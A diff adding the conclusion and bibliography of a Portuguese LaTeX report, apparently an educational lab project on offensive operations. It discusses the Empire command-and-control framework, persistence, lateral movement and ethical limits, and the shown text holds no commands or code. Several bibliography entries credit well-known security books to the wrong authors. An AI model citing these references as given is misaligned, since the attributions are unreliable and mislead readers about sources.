+    \item Aumento do impacto operacional decorrente de acessos não autorizados.
+\end{itemize}
+
+\subsection{Análise Técnica}
+
+Os testes demonstraram que plataformas de Comando e Controle fornecem elevado nível de automação e centralização para operações pós-exploração. O Empire permitiu executar atividades de reconhecimento, coleta de informações e gerenciamento de agentes de forma organizada e escalável. Em ambientes corporativos, a presença de um agente de C2 ativo representa um risco significativo, uma vez que possibilita a execução remota de tarefas, a ampliação da visibilidade do ambiente e a coordenação de ações subsequentes a partir de um único ponto de controle. Os resultados reforçam a importância da monitoração contínua de endpoints, da segmentação de rede e da implementação de mecanismos de detecção capazes de identificar comportamentos compatíveis com frameworks modernos de Comando e Controle.
+
+\section{Reflexão Final Integrada}
+
+\subsection{Evolução do Acesso Remoto até Operações de Comando e Controle}
+
+Ao longo das atividades desenvolvidas foi possível observar a evolução progressiva das técnicas de acesso remoto utilizadas em operações ofensivas. Inicialmente, foram empregados shells reversos simples, capazes de fornecer acesso remoto básico aos sistemas comprometidos. Posteriormente, técnicas de pivoting permitiram expandir o alcance do atacante para redes inicialmente inacessíveis, demonstrando como um único ativo comprometido pode servir como ponto de apoio para novas etapas da operação.
+
+Com a introdução de mecanismos de evasão, canais ocultos e exfiltração simulada de dados, observou-se um aumento na complexidade operacional e na capacidade de reduzir a visibilidade das atividades realizadas. Finalmente, a utilização do framework Empire evidenciou a transição para uma arquitetura completa de Comando e Controle (C2), caracterizada pela centralização do gerenciamento de agentes, automação de tarefas e coordenação simultânea de múltiplos sistemas comprometidos.
+
+\subsection{Riscos Associados à Persistência e Movimentação Lateral}
+
+Os experimentos realizados demonstraram que mecanismos de persistência representam um dos principais riscos para organizações, pois permitem que um invasor mantenha acesso contínuo aos sistemas mesmo após interrupções de conexão ou reinicializações dos equipamentos. Uma vez estabelecida a persistência, o atacante pode executar atividades de reconhecimento, coleta de informações e preparação para ações futuras sem a necessidade de repetir a exploração inicial.
+
+Da mesma forma, a movimentação lateral amplia significativamente o impacto de um comprometimento. O acesso a sistemas intermediários possibilita alcançar segmentos internos da rede, servidores críticos e recursos sensíveis que originalmente não estariam expostos diretamente. Em ambientes corporativos, essa capacidade pode resultar na propagação do comprometimento entre diferentes ativos, aumentando os riscos operacionais, financeiros e reputacionais para a organização.
+
+\subsection{Limites Éticos e Legais do Uso de Empire e Ferramentas de C2}
+
+Ferramentas de Comando e Controle, como o Empire, possuem aplicações legítimas em atividades de testes de invasão, Red Team, pesquisas acadêmicas e treinamento de profissionais de segurança da informação. Entretanto, seu uso deve ocorrer exclusivamente em ambientes autorizados e dentro de escopos previamente definidos.
+
+A utilização dessas ferramentas sem autorização pode configurar violação de políticas corporativas, infrações contratuais e até mesmo crimes previstos na legislação relacionada a sistemas computacionais. Além dos aspectos legais, existe uma responsabilidade ética associada ao profissional de segurança, que deve garantir que os conhecimentos adquiridos sejam empregados para fortalecer mecanismos de defesa, identificar vulnerabilidades e contribuir para a proteção das organizações.
+
+Dessa forma, os exercícios realizados neste projeto tiveram caráter exclusivamente educacional e controlado, sendo conduzidos em ambiente laboratorial isolado. As atividades permitiram compreender tanto as capacidades ofensivas das ferramentas estudadas quanto a importância da implementação de controles defensivos capazes de detectar, impedir e responder adequadamente a ameaças modernas baseadas em persistência, movimentação lateral e infraestruturas de Comando e Controle.
+
+\subsection{Considerações Finais}
+
+A realização deste projeto proporcionou uma visão prática e integrada das diferentes etapas de uma operação ofensiva moderna. Desde a obtenção do acesso inicial até a utilização de plataformas avançadas de Comando e Controle, foi possível compreender como cada fase contribui para a expansão e manutenção do comprometimento dentro de um ambiente alvo.
+
+Os resultados obtidos reforçam a importância da aplicação de boas práticas de segurança, incluindo segmentação de redes, monitoramento contínuo, controle de privilégios, proteção de credenciais e implementação de soluções de detecção e resposta a incidentes. Em conjunto, essas medidas reduzem significativamente a eficácia das técnicas estudadas e aumentam a resiliência das organizações diante de ameaças cibernéticas contemporâneas.
+
+\begin{thebibliography}{99}
+
+\bibitem{mitre}
+MITRE Corporation.
+\textit{MITRE ATT\&CK Framework}.
+Disponível em: \url{https://attack.mitre.org}.
+Acesso em: 20 jun. 2026.
+
+\bibitem{metasploit}
+RAPID7.
+\textit{Metasploit Framework Documentation}.
+Disponível em: \url{https://docs.rapid7.com/metasploit}.
+Acesso em: 20 jun. 2026.
+
+\bibitem{empire}
+BC-Security.
+\textit{Empire Documentation}.
+Disponível em: \url{https://github.com/BC-SECURITY/Empire}.
+Acesso em: 20 jun. 2026.
+
+\bibitem{kali}
+Offensive Security.
+\textit{Kali Linux Documentation}.
+Disponível em: \url{https://www.kali.org/docs}.
+Acesso em: 20 jun. 2026.
+
+\bibitem{nmap}
+LYON, Gordon.
+\textit{Nmap Network Scanning: The Official Nmap Project Guide to Network Discovery and Security Scanning}.
+Sunnyvale: Insecure.Com LLC, 2009.
+
+\bibitem{redteam}
+MCSHANE, Joe.
+\textit{Hands-On Red Team Tactics: A Practical Guide to Effective Cybersecurity Operations}.
+Birmingham: Packt Publishing, 2023.
+
+\bibitem{blackhatbash}
+HASSAN, Razi.
+\textit{Black Hat Bash: Creative Scripting for Hackers and Pentesters}.
+San Francisco: No Starch Press, 2023.
+
+\bibitem{pentest}
+WEIDMAN, Georgia.
+\textit{Penetration Testing: A Hands-On Introduction to Hacking}.
+San Francisco: No Starch Press, 2014.
+
+\bibitem{redteamfield}
+KENNEDY, David; O'GORMAN, Jim; KERNS, Devon; AHARONI, Mati.
+\textit{Metasploit: The Penetration Tester's Guide}.
+San Francisco: No Starch Press, 2011.
+
+\bibitem{adsecurity}
+SCHROEDER, Sean; WARNER, Matt.
+\textit{Red Team Development and Operations: A Practical Guide}.
+Indianapolis: Wiley, 2022.
+
+\bibitem{linux}
+SHOTTS, William.
+\textit{The Linux Command Line}.
+2.ed. San Francisco: No Starch Press, 2019.
+
+\bibitem{owasp}
+OWASP Foundation.
+\textit{OWASP Testing Guide v4}.
+Disponível em: \url{https://owasp.org/www-project-web-security-testing-guide}.
+Acesso em: 20 jun. 2026.
+
+\end{thebibliography}
+
+
+\end{document}
